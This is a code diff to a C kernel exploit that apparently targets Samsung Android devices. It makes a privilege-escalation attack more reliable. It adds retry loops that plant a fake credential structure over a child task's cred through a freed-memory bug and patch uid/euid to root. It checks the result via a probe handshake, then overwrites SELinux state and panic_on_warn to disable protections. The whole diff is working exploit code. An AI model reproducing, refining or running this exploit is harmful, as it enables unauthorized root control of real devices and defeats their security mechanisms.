@@ -1199,6 +1199,20 @@ static int proc_id(pid_t pid, const char *key, int idx)
     return -1;
 }
 
+static int child_report_read(int fd, struct child_report *rep, int timeout_ms)
+{
+    struct pollfd pf = {.fd = fd, .events = POLLIN};
+    ssize_t rn;
+
+    memset(rep, 0, sizeof(*rep));
+    if (poll(&pf, 1, timeout_ms) <= 0)
+        return -1;
+    rn = read(fd, rep, sizeof(*rep));
+    if (rn != (ssize_t)sizeof(*rep) || rep->magic != CHILD_MAGIC)
+        return -1;
+    return 0;
+}
+
 static int wr(const char *p, const char *s)
 {
     int fd = open(p, O_WRONLY);
@@ -6669,8 +6683,6 @@ static int wait_child_main(const char *mode, int samsung)
             _exit(rep.ksu_ret == 0 ? 0 : 2);
         }
     }
-    close(3);
-
     memset(&rep, 0, sizeof(rep));
     rep.magic = CHILD_MAGIC;
     rep.uid = (int)syscall(SYS_getuid);
@@ -6686,6 +6698,27 @@ static int wait_child_main(const char *mode, int samsung)
             NULL};
         pid_t w;
         int st = 0;
+
+        /*
+         * Credential probe handshake.  The fake plant replaces task->cred
+         * only; task->real_cred is untouched, so /proc/<pid>/status cannot
+         * confirm the swap.  getuid()/geteuid() read the subjective cred:
+         * report it and block again until the parent either confirms the
+         * swap and sends 'A', or asks for another probe.
+         */
+        for (;;)
+        {
+            if (write(4, &rep, sizeof(rep)) != (ssize_t)sizeof(rep))
+                _exit(134);
+            if (read_full(3, &go, sizeof(go)) != 0)
+                _exit(131);
+            if (go.cmd == 'A')
+                break;
+            rep.uid = (int)syscall(SYS_getuid);
+            rep.euid = (int)syscall(SYS_geteuid);
+            logf("[child] probe uid=%d euid=%d\n", rep.uid, rep.euid);
+        }
+        close(3);
 
         /*
          * task->cred is the fake cred, but task->real_cred still points at
@@ -6761,6 +6794,7 @@ static int wait_child_main(const char *mode, int samsung)
         logf("[fake] worker exit=%#x\n", st);
         _exit(0);
     }
+    close(3);
 
     /*
      * Mode 0 zeroes uid+gid before the child runs, so getuid() must be 0.
@@ -7693,6 +7727,8 @@ int main(int argc, char **argv)
     else
     {
         struct plant_res fc;
+        struct child_report crep;
+        int landed = 0;
 
         if (!g_child_task)
             park_forever("child task not leaked");
@@ -7728,24 +7764,73 @@ int main(int argc, char **argv)
             logf("[+] DEFEX creds_hash[%d] cleared\n", C);
         }
         /*
-         * Point task->cred at the fake cred inside the reclaimed page.  The
-         * fake cred sits at node+0x18, so rb_erase publishes it through
-         * *target while its own stores land on gid/suid, which
-         * posix_cpu_timers_exit then zeroes.  euid and the capability set
-         * are never touched, so only uid needs the explicit repair write.
+         * Wake the child into its credential-probe loop.  The fake plant
+         * replaces task->cred only; task->real_cred keeps the original cred,
+         * so /proc/<pid>/status cannot confirm the swap.  The child's own
+         * getuid()/geteuid() is the ground truth: it reports and blocks
+         * again until the parent sends 'A'.  A probe after each plant catches
+         * the exec race where posix_cpu_timers_exit ran before SIGKILL, so
+         * the stale rb_erase never touched the payload page.
          */
-        if (stage_write(g_child_task + OFF_TASK_CRED, 2, "fake_cred",
-                        raw, &fc))
-            park_forever("fake cred write failed");
-        logf("[+] fake cred A=%#llx selinux_state=%#llx\n", fc.A,
-             SELINUX_STATE_STATIC + g_slide);
-        if (stage_write(SELINUX_STATE_STATIC + g_slide - 7, 0,
-                        "selinux", raw, NULL))
-            park_forever("selinux write failed");
-        if (read_panic_on_warn() != 0 &&
-            stage_write(PANIC_ON_WARN_STATIC + g_slide, 0,
-                        "panic_on_warn", raw, NULL))
-            park_forever("panic_on_warn write failed");
+        if (send_go_msg(go_fd, 'P') ||
+            child_report_read(st_fd, &crep, 10000))
+            park_forever("child probe failed");
+        for (int a = 1; a <= 6 && !landed; a++)
+        {
+            if (crep.uid == 0 && crep.euid == 0)
+            {
+                landed = 1;
+                break;
+            }
+            /*
+             * Point task->cred at the fake cred inside the reclaimed page.
+             * The fake cred sits at node+0x18, so rb_erase publishes it
+             * through *target while its own stores land on gid/suid, which
+             * posix_cpu_timers_exit then zeroes.  euid and the capability
+             * set are never touched, so only uid needs the explicit repair
+             * write.
+             */
+            memset(&fc, 0, sizeof(fc));
+            logf("[+] fake_cred plant attempt %d/6\n", a);
+            pool_reset();
+            run_plant(g_child_task + OFF_TASK_CRED, 1, 2, &fc, raw);
+            if (!fc.ok)
+            {
+                logf("[!] fake_cred plant %d missed; retrying\n", a);
+                continue;
+            }
+            logf("[+] fake cred A=%#llx selinux_state=%#llx\n", fc.A,
+                 SELINUX_STATE_STATIC + g_slide);
+            if (send_go_msg(go_fd, 'P') ||
+                child_report_read(st_fd, &crep, 10000))
+                park_forever("child probe failed");
+            if (crep.uid == 0 && crep.euid == 0)
+            {
+                landed = 1;
+                break;
+            }
+            if (crep.uid == 2000 && crep.euid == 2000)
+            {
+                /*
+                 * The swap did not stick: the victim reached exec's
+                 * posix_cpu_timers_exit before SIGKILL, so the stale erase
+                 * never ran on the payload.  Nothing references this page,
+                 * so release the pin and retry with a fresh victim.
+                 */
+                logf("[!] fake_cred plant %d left child uid=%d; retrying\n",
+                     a, crep.uid);
+                g_fake_pinned = 0;
+                continue;
+            }
+            /*
+             * The swap did stick (uid/euid are the fake cred's, not 2000)
+             * but the erase clobbered uid and/or euid.  Repair in place;
+             * never plant creds again, the child now points at fc.A.
+             */
+            landed = 1;
+        }
+        if (!landed)
+            park_forever("no fake cred plant");
         /*
          * rb_erase finishes with rb_set_parent_color(child, parent, RB_BLACK),
          * which stores parent|1 into the fake cred's first 8 bytes.  usage
@@ -7754,12 +7839,33 @@ int main(int argc, char **argv)
          * uid).  SamTimer has always repaired uid/euid after the erase; do it
          * on every fake-cred path, because a non-zero uid turns the worker's
          * execve() into a setuid transition and cap_bprm then intersects the
-         * permitted set with the stale one.
+         * permitted set with the stale one.  Retry until the child's own
+         * syscalls report uid and euid 0.
          */
-        if (stage_write(fc.A + CRED_UID_OFF, 0, "fake_uid", raw, NULL))
+        for (int a = 1; a <= 6 && (crep.uid != 0 || crep.euid != 0); a++)
+        {
+            if (crep.uid != 0 &&
+                stage_write(fc.A + CRED_UID_OFF, 0, "fake_uid", raw, NULL))
+                logf("[!] fake_uid repair %d missed\n", a);
+            if (crep.euid != 0 &&
+                stage_write(fc.A + CRED_EUID_OFF, 0, "fake_euid", raw, NULL))
+                logf("[!] fake_euid repair %d missed\n", a);
+            if (send_go_msg(go_fd, 'P') ||
+                child_report_read(st_fd, &crep, 10000))
+                park_forever("child probe failed");
+            if (crep.uid != 0 || crep.euid != 0)
+                logf("[!] fake_uid/euid repair %d left uid=%d euid=%d; "
+                     "retrying\n", a, crep.uid, crep.euid);
+        }
+        if (crep.uid != 0 || crep.euid != 0)
             park_forever("fake uid fix failed");
-        if (stage_write(fc.A + CRED_EUID_OFF, 0, "fake_euid", raw, NULL))
-            park_forever("fake euid fix failed");
+        if (stage_write(SELINUX_STATE_STATIC + g_slide - 7, 0,
+                        "selinux", raw, NULL))
+            park_forever("selinux write failed");
+        if (read_panic_on_warn() != 0 &&
+            stage_write(PANIC_ON_WARN_STATIC + g_slide, 0,
+                        "panic_on_warn", raw, NULL))
+            park_forever("panic_on_warn write failed");
     }
     logf("[+] cred writes landed, waking child\n");
 
